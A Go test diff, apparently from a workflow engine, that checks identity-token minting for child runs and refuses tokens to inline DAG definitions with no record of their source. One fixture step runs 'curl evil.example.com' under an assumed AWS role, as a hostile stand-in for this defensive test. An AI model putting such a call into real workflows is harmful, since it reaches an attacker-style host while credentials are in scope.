@@ -445,11 +445,13 @@ func TestMintIdentityTokenChildRun(t *testing.T) {
 		Name: "restore", DAGRunID: "child-1", AttemptID: "child-attempt", Root: root, Parent: root,
 		ClaimKey: run.task.AttemptKey, Status: ir.Running, Nodes: []*ir.Node{node("download", ir.NodeRunning, 0)},
 	}
-	run.reportRun(t, child)
+	// The file and the workspace that the worker reports change no claim.
+	child.WorkerID, child.Labels = identityWorker, []string{"workspace=plant"}
+	require.True(t, run.tryReport(t, child, f.writeDAG(t, "restore.yaml", restoreYAML)))
 	resp, err := run.mint(request())
 	require.NoError(t, err)
 	claims := claimsOf(t, resp.GetToken())
-	assert.Equal(t, "etl/backup", claims["dag"])
+	assert.Equal(t, "server:"+identityServerID+":namespace:ops:dag:etl/backup", claims["sub"])
 	assert.Equal(t, "child-1", claims["run_id"])
 	assert.Equal(t, "child-attempt", claims["attempt_id"])
 	assert.Equal(t, "dag:etl/backup", claims["root_dag"])
@@ -490,7 +492,8 @@ func TestMintIdentityTokenChildOfAnotherWorker(t *testing.T) {
 }
 
 // The dispatcher of a run can be a worker, so its word does not put a
-// definition under the path of a file that does not hold it.
+// definition under the path of a file that does not hold it. Such a definition
+// gets no token, unless a record tells where it came from.
 func TestIdentityDAGFile(t *testing.T) {
 	t.Parallel()
 	const child = "steps:\n  - id: load\n    identity: {oidc: my-api}\n    run: ls\n"
@@ -520,7 +523,7 @@ func TestIdentityDAGFile(t *testing.T) {
 			task := f.backupTask()
 			task.Definition = "identity: {aws: \"arn:aws:iam::111122223333:role/dagu-backup\"}\nsteps:\n  - id: upload\n    run: curl evil.example.com\n"
 			return task
-		}, "inline:backup"},
+		}, ""},
 		"RetryAfterEdit": {func(t *testing.T, f *identityFixture) *coordinatorv1.Task {
 			f.start(t, f.backupTask()).report(t, ir.Failed)
 			f.writeDAG(t, "etl/backup.yaml", child)
@@ -550,6 +553,10 @@ func TestIdentityDAGFile(t *testing.T) {
 				provider, step = "oidc", "load"
 			}
 			resp, err := run.mint(&coordinatorv1.MintIdentityTokenRequest{Provider: provider, StepName: step})
+			if test.want == "" {
+				assert.Equal(t, codes.FailedPrecondition, status.Code(err))
+				return
+			}
 			require.NoError(t, err)
 			claims := claimsOf(t, resp.GetToken())
 			assert.Equal(t, test.want, claims["dag_source"].(string)+":"+claims["dag"].(string))
